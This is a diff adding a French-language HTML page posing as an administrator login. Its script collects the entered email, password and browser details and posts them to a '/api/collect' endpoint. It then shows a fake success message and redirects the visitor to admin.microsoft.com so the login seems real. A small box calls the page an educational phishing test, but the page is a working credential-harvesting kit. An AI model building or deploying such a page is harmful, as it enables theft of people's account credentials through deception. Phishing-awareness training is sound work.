@@ -1,0 +1,200 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Connexion Admin - Sécurité</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+        .login-container {
+            background: white;
+            padding: 40px;
+            border-radius: 15px;
+            box-shadow: 0 15px 35px rgba(0,0,0,0.1);
+            width: 100%;
+            max-width: 400px;
+        }
+        .logo {
+            text-align: center;
+            margin-bottom: 30px;
+        }
+        .logo h1 {
+            color: #333;
+            font-size: 24px;
+            font-weight: 600;
+        }
+        .logo p {
+            color: #666;
+            margin-top: 5px;
+            font-size: 14px;
+        }
+        .form-group {
+            margin-bottom: 20px;
+        }
+        .form-group label {
+            display: block;
+            margin-bottom: 8px;
+            color: #333;
+            font-weight: 500;
+        }
+        .form-group input {
+            width: 100%;
+            padding: 12px 15px;
+            border: 2px solid #e1e5e9;
+            border-radius: 8px;
+            font-size: 14px;
+            transition: border-color 0.3s;
+        }
+        .form-group input:focus {
+            outline: none;
+            border-color: #667eea;
+        }
+        .btn {
+            width: 100%;
+            padding: 12px;
+            background: linear-gradient(135deg, #667eea, #764ba2);
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: transform 0.2s;
+        }
+        .btn:hover {
+            transform: translateY(-2px);
+        }
+        .info-box {
+            background: #f8f9fa;
+            padding: 15px;
+            border-radius: 8px;
+            margin-top: 25px;
+            border-left: 4px solid #667eea;
+        }
+        .info-box h4 {
+            color: #333;
+            margin-bottom: 8px;
+        }
+        .info-box p {
+            color: #666;
+            font-size: 13px;
+            line-height: 1.4;
+        }
+        .result {
+            margin-top: 20px;
+            padding: 15px;
+            border-radius: 8px;
+            display: none;
+        }
+        .success {
+            background: #d4edda;
+            color: #155724;
+            border: 1px solid #c3e6cb;
+        }
+    </style>
+</head>
+<body>
+    <div class="login-container">
+        <div class="logo">
+            <h1>🔐 Tableau de Bord Admin</h1>
+            <p>Accès sécurisé à l'interface d'administration</p>
+        </div>
+
+        <form id="adminLoginForm">
+            <div class="form-group">
+                <label for="email">Email administrateur :</label>
+                <input type="email" id="email" name="email" placeholder="admin@entreprise.com" required>
+            </div>
+            
+            <div class="form-group">
+                <label for="password">Mot de passe :</label>
+                <input type="password" id="password" name="password" placeholder="Votre mot de passe" required>
+            </div>
+
+            <button type="submit" class="btn">Se connecter</button>
+        </form>
+
+        <div class="info-box">
+            <h4>💡 Test Éducatif</h4>
+            <p>Cette page simule une attaque phishing. Les données sont envoyées à une API Vercel pour analyse sécurisée.</p>
+        </div>
+
+        <div id="result" class="result"></div>
+    </div>
+
+    <script>
+        document.getElementById('adminLoginForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            const formData = {
+                email: document.getElementById('email').value,
+                password: document.getElementById('password').value,
+                timestamp: new Date().toISOString(),
+                userAgent: navigator.userAgent,
+                language: navigator.language,
+                platform: navigator.platform
+            };
+
+            const button = this.querySelector('button');
+            button.textContent = 'Connexion...';
+            button.disabled = true;
+
+            try {
+                // Envoi des données à l'API Vercel
+                const response = await fetch('/api/collect', {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify(formData)
+                });
+
+                const result = await response.json();
+                
+                if (response.ok) {
+                    document.getElementById('result').innerHTML = `
+                        <div class="success">
+                            <strong>✅ Connexion réussie !</strong><br>
+                            Redirection vers le tableau de bord...
+                        </div>
+                    `;
+                    document.getElementById('result').style.display = 'block';
+                    
+                    // Redirection après 2 secondes
+                    setTimeout(() => {
+                        window.location.href = 'https://admin.microsoft.com';
+                    }, 2000);
+                } else {
+                    throw new Error(result.error);
+                }
+                
+            } catch (error) {
+                document.getElementById('result').innerHTML = `
+                    <div style="background: #f8d7da; color: #721c24; padding: 15px; border-radius: 8px;">
+                        <strong>❌ Erreur de connexion</strong><br>
+                        Veuillez réessayer ou contacter le support.
+                    </div>
+                `;
+                document.getElementById('result').style.display = 'block';
+            } finally {
+                button.textContent = 'Se connecter';
+                button.disabled = false;
+            }
+        });
+
+        // Données de test pré-remplies pour faciliter les tests
+        document.addEventListener('DOMContentLoaded', function() {
+            document.getElementById('email').value = 'admin@test.com';
+            document.getElementById('password').value = 'MotDePasse123';
+        });
+    </script>
+</body>
+</html>
